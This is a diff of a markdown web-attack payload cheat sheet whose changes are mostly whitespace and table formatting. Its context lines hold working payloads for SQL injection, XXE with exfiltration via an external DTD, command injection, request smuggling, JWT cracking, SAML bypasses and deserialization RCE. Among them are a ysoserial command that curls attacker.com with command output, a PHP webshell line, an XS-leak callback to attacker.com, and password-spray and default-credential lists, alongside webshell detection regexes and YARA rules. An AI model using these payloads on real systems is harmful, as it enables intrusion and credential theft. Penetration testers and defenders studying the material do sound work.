@@ -141,6 +141,7 @@ admin' #
 ```
 
 ### WAF Bypass
+
 ```sql
 ' /*!UNION*/ /*!SELECT*/ NULL--
 'UNION%23comment%0ASELECT--
@@ -260,6 +261,7 @@ ${{<%[%'"}}%\.   (polyglot detection)
 ## XXE (XML External Entity)
 
 ### Basic
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
@@ -283,6 +285,7 @@ ${{<%[%'"}}%\.   (polyglot detection)
 ```
 
 evil.dtd:
+
 ```xml
 <!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://COLLAB/?f=%file;'>">
@@ -304,6 +307,7 @@ evil.dtd:
 ## Command Injection
 
 ### Detection
+
 ```
 ; id
 | id
@@ -341,6 +345,7 @@ w'h'o'am'i
 ## Path Traversal
 
 ### Basic
+
 ```
 ../../../etc/passwd
 ..%2f..%2f..%2fetc%2fpasswd
@@ -393,6 +398,7 @@ eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.PAYLOAD.
 ```bash
 hashcat -a 0 -m 16500 token.jwt /usr/share/wordlists/rockyou.txt
 ```
+
 Common secrets: `secret`, `password`, `123456`, `jwt_secret`, `your-256-bit-secret`
 
 ### kid Injection
@@ -426,12 +432,14 @@ function forgeJWT(secret, role, claims={}) {
 ## Prototype Pollution
 
 ### Detection
+
 ```
 ?__proto__[test]=polluted
 ?constructor[prototype][test]=polluted
 ```
 
 ### XSS Gadgets
+
 ```javascript
 Object.prototype.innerHTML = '<img src=x onerror=alert(1)>'
 Object.prototype.srcdoc = '<img src=x onerror=alert(1)>'
@@ -442,6 +450,7 @@ Object.prototype.srcdoc = '<img src=x onerror=alert(1)>'
 ## CSRF Bypass
 
 ### Origin: null (sandboxed iframe)
+
 ```html
 <iframe sandbox="allow-scripts allow-forms" srcdoc="
   <form method='POST' action='https://TARGET/'>
@@ -452,12 +461,14 @@ Object.prototype.srcdoc = '<img src=x onerror=alert(1)>'
 ```
 
 ### SameSite=Lax Bypass
+
 ```html
 <!-- GET requests from cross-site navigations send cookies -->
 <script>window.location = 'https://TARGET/action?param=value'</script>
 ```
 
 ### Next.js Server Actions
+
 ```bash
 curl -s https://TARGET/ | grep -oE '\$ACTION_ID_[a-f0-9]+'
 curl -X POST https://TARGET/ -H "Content-Type: multipart/form-data; boundary=----x" -H "Origin: null" \
@@ -469,27 +480,32 @@ curl -X POST https://TARGET/ -H "Content-Type: multipart/form-data; boundary=---
 ## GraphQL Payloads
 
 ### Introspection
+
 ```graphql
 { __schema { types { name fields { name type { name } } } } }
 ```
 
 ### Introspection Bypass
+
 ```graphql
 { __schema\n{ types { name } } }
 { __schema\t{ types { name } } }
 ```
 
 ### Batching (rate limit / 2FA brute force)
+
 ```json
 [{"query":"mutation{login(otp:\"0000\")}"},{"query":"mutation{login(otp:\"0001\")}"}]
 ```
 
 ### Alias Batching
+
 ```graphql
 { a1: user(id:1){email} a2: user(id:2){email} a3: user(id:3){email} }
 ```
 
 ### IDOR
+
 ```graphql
 mutation { updateEmail(userId: "VICTIM_ID", email: "attacker@evil.com") { success } }
 ```
@@ -499,6 +515,7 @@ mutation { updateEmail(userId: "VICTIM_ID", email: "attacker@evil.com") { succes
 ## HTTP Request Smuggling
 
 ### CL.TE
+
 ```http
 POST / HTTP/1.1
 Host: TARGET
@@ -511,6 +528,7 @@ G
 ```
 
 ### TE.CL
+
 ```http
 POST / HTTP/1.1
 Host: TARGET
@@ -524,6 +542,7 @@ SMUGGLED
 ```
 
 ### TE Obfuscation
+
 ```
 Transfer-Encoding: xchunked
 Transfer-Encoding: chunked
@@ -536,11 +555,13 @@ Transfer-Encoding:[tab]chunked
 ## Web Cache Poisoning
 
 ### X-Forwarded-Host Injection
+
 ```bash
 curl -H "X-Forwarded-Host: evil.com" https://TARGET/page
 ```
 
 ### Cache Deception
+
 ```
 https://TARGET/account/settings.js
 https://TARGET/account;.js
@@ -548,6 +569,7 @@ https://TARGET/account%3B.js
 ```
 
 ### Unkeyed Header Injection
+
 ```
 X-Forwarded-For: "><script>alert(1)</script>
 X-Original-URL: /admin
@@ -558,6 +580,7 @@ X-Original-URL: /admin
 ## Race Condition
 
 ### Shell (curl parallel)
+
 ```bash
 seq 20 | xargs -P 20 -I {} curl -s -X POST https://TARGET/redeem \
   -H "Authorization: Bearer $TOKEN" -d 'code=PROMO10' &
@@ -565,6 +588,7 @@ wait
 ```
 
 ### TOCTOU Targets
+
 ```
 POST /api/cart/coupon         (coupon redemption)
 POST /api/gift-card/redeem    (gift card)
@@ -578,6 +602,7 @@ POST /api/otp/verify          (OTP brute via racing)
 ## OIDC Attack Payloads
 
 ### Cross-Origin Token Exchange (CORS wildcard)
+
 ```javascript
 const res = await fetch('https://TARGET/api/v1/oidc/token', {
   method: 'POST',
@@ -591,12 +616,14 @@ const res = await fetch('https://TARGET/api/v1/oidc/token', {
 ```
 
 ### Open Redirect in Login
+
 ```
 https://TARGET/api/auth/login?returnTo=https://evil.com/phish
 https://TARGET/api/auth/login?returnTo=//evil.com
 ```
 
 ### Host Header Injection
+
 ```bash
 curl -H "X-Forwarded-Host: evil.com" -H "X-Forwarded-Proto: https" https://TARGET/api/login-callback
 ```
@@ -606,12 +633,14 @@ curl -H "X-Forwarded-Host: evil.com" -H "X-Forwarded-Proto: https" https://TARGE
 ## Timing Side-Channel
 
 ### Detect Unsafe Comparison
+
 ```bash
 grep -rn "\.digest(" --include="*.ts" --include="*.js" -A 3 | grep "==="
 grep -rn "timingSafeEqual" --include="*.ts"
 ```
 
 ### Local Timing Measurement
+
 ```javascript
 const {performance} = require('perf_hooks');
 function measure(fn, a, b, n=500000) {
@@ -650,6 +679,7 @@ admin)(&)
 ## File Upload Bypass
 
 ### Extension Bypass
+
 ```
 .php .php3 .php4 .php5 .phtml .phar .shtml
 .asp .aspx .ashx .cer
@@ -659,6 +689,7 @@ file.php%00.jpg
 ```
 
 ### Content-Type Bypass
+
 ```
 Content-Type: image/jpeg (with .php extension)
 GIF89a; <?php system($_GET['cmd']); ?>
@@ -669,6 +700,7 @@ GIF89a; <?php system($_GET['cmd']); ?>
 ## Mass Assignment
 
 ### Common Payloads
+
 ```json
 {"username":"user","email":"u@e.com","isAdmin":true}
 {"username":"user","role":"admin"}
@@ -678,6 +710,7 @@ GIF89a; <?php system($_GET['cmd']); ?>
 ```
 
 ### Where to Find
+
 - Registration forms (add `role`, `isAdmin`, `admin`, `is_staff`)
 - Profile edit (add `credits`, `balance`, `plan`)
 - API PUT/PATCH endpoints — always try adding undocumented fields
@@ -688,8 +721,9 @@ GIF89a; <?php system($_GET['cmd']); ?>
 ## Insecure Deserialization
 
 ### Identify Serialized Data
+
 | Type | Hex Header | Base64 Prefix |
-|------|------------|---------------|
+| ------ | ------------ | --------------- |
 | Java | `AC ED` | `rO` |
 | PHP | `4F 3A` | `Tz` |
 | Python Pickle | `80 04 95` | `gASV` |
@@ -697,6 +731,7 @@ GIF89a; <?php system($_GET['cmd']); ?>
 | .NET BinaryFormatter | `FF 01` | `/w` |
 
 ### Exploitation Tools
+
 ```bash
 # Java — ysoserial
 java -jar ysoserial.jar CommonsCollections6 "curl attacker.com/$(id | base64)" | base64
@@ -719,18 +754,21 @@ print(base64.b64encode(pickle.dumps(RCE())).decode())
 ## SAML Attacks
 
 ### Signature Stripping
+
 ```xml
 <!-- Remove <ds:Signature>...</ds:Signature> entirely, set NameID to target user -->
 <saml2:NameID>admin</saml2:NameID>
 ```
 
 ### XML Comment Injection (CVE-2017-11427-30)
+
 ```xml
 <saml2:NameID>user@target.com<!--.evil.com--></saml2:NameID>
 <!-- Parser strips comment → authenticates as user@target.com -->
 ```
 
 ### XXE in SAML
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
@@ -738,8 +776,9 @@ print(base64.b64encode(pickle.dumps(RCE())).decode())
 ```
 
 ### XML Signature Wrapping (XSW) Variants
+
 | Variant | Structure |
-|---------|-----------|
+| --------- | ----------- |
 | XSW1 | Clone unsigned Response appended AFTER existing signature |
 | XSW2 | Clone unsigned Response inserted BEFORE existing signature |
 | XSW3 | Clone unsigned Assertion inserted BEFORE legitimate signed Assertion |
@@ -752,6 +791,7 @@ print(base64.b64encode(pickle.dumps(RCE())).decode())
 ## XS-Leaks (Cross-Site Information Leaks)
 
 ### XS-Search (Boolean Oracle)
+
 ```javascript
 let win = window.open('https://target.com/search?q=GUESS');
 setTimeout(() => {
@@ -763,6 +803,7 @@ setTimeout(() => {
 ```
 
 ### Timing Oracle
+
 ```javascript
 let start = performance.now();
 let img = new Image();
@@ -774,6 +815,7 @@ img.src = 'https://target.com/api/profile?id=VICTIM';
 ```
 
 ### Error Oracle (Status Code Leak)
+
 ```javascript
 let s = document.createElement('script');
 s.onerror = () => fetch('https://attacker.com/?status=error');
@@ -783,8 +825,9 @@ document.head.appendChild(s);
 ```
 
 ### Oracle Quick Reference
+
 | Oracle | What It Leaks |
-|--------|---------------|
+| -------- | --------------- |
 | Frame count (`win.length`) | iframes on page = user state / search results |
 | Script `onload`/`onerror` | HTTP status code of cross-origin resource |
 | `<img>` `onload`/`onerror` | Resource exists or not |
@@ -818,7 +861,7 @@ MiniKit.trigger('miniapp-wallet-auth', {
 ## Encoding Reference
 
 | Encoding | `<` | `>` | `"` | `'` | `/` |
-|----------|-----|-----|-----|-----|-----|
+| ---------- | ----- | ----- | ----- | ----- | ----- |
 | URL | %3C | %3E | %22 | %27 | %2F |
 | Double URL | %253C | %253E | %2522 | %2527 | %252F |
 | HTML | &lt; | &gt; | &quot; | &#x27; | &#x2F; |
@@ -839,6 +882,7 @@ MiniKit.trigger('miniapp-wallet-auth', {
 ## Password Lists
 
 ### Top 50 Most Common
+
 ```
 123456 password 123456789 12345678 12345 1234567 qwerty abc123 000000
 iloveyou 111111 password1 123123 admin letmein welcome monkey dragon
@@ -849,7 +893,7 @@ admin123 root toor pass test guest user login changeme default
 ### Default Service Credentials
 
 | Service | Username | Password |
-|---------|----------|----------|
+| --------- | ---------- | ---------- |
 | WordPress/Joomla | admin | admin |
 | Tomcat | tomcat | tomcat |
 | Jenkins/Grafana | admin | admin |
@@ -861,6 +905,7 @@ admin123 root toor pass test guest user login changeme default
 | Ubiquiti | ubnt | ubnt |
 
 ### Password Spray (seasonal)
+
 ```
 Winter2025! Spring2025! Summer2025! Fall2025!
 Password1! Welcome1! Company1! Company@1
@@ -872,16 +917,19 @@ January2025! ... December2025!
 ## Username Lists
 
 ### Universal Defaults
+
 ```
 admin administrator root user test guest demo superuser sysadmin support operator manager service default
 ```
 
 ### Database
+
 ```
 root sa postgres oracle mysql dba sysdba mongodb redis
 ```
 
 ### User Enumeration Techniques
+
 ```bash
 # Response size difference
 curl -s -o /dev/null -w "%{http_code} %{size_download}" -X POST https://target.com/login -d "username=admin&password=wrong"
@@ -983,6 +1031,7 @@ gitleaks detect --source . --report-format json
 # WEB SHELL DETECTION
 
 ## PHP Signatures
+
 ```regex
 eval\s*\(\s*(base64_decode|str_rot13|gzinflate|gzuncompress)
 \b(system|exec|passthru|shell_exec|proc_open|popen)\s*\(\s*\$_(GET|POST|REQUEST|COOKIE)
@@ -991,6 +1040,7 @@ assert\s*\(\s*\$_(GET|POST|REQUEST|COOKIE)
 ```
 
 ## YARA Rules
+
 ```yara
 rule PHP_Webshell_Generic {
     strings:
@@ -1003,6 +1053,7 @@ rule PHP_Webshell_Generic {
 ```
 
 ## Detection Commands
+
 ```bash
 grep -rn "eval(base64_decode" /var/www/html/
 grep -rn "system(\$_" /var/www/html/
@@ -1015,11 +1066,13 @@ grep "POST" /var/log/apache2/access.log | grep "\.php" | grep -v "wp-login\|wp-a
 ## Polyglots
 
 ### XSS/SQLi
+
 ```
 ';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>
 ```
 
 ### XXE/SSRF (SVG)
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
@@ -1029,6 +1082,7 @@ grep "POST" /var/log/apache2/access.log | grep "\.php" | grep -v "wp-login\|wp-a
 ---
 
 ## External References
+
 - [SecLists](https://github.com/danielmiessler/SecLists) — Comprehensive wordlists
 - [PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings) — 65 payload categories
 - [HowToHunt](https://github.com/KathanP19/HowToHunt) — 44 vuln categories, step-by-step
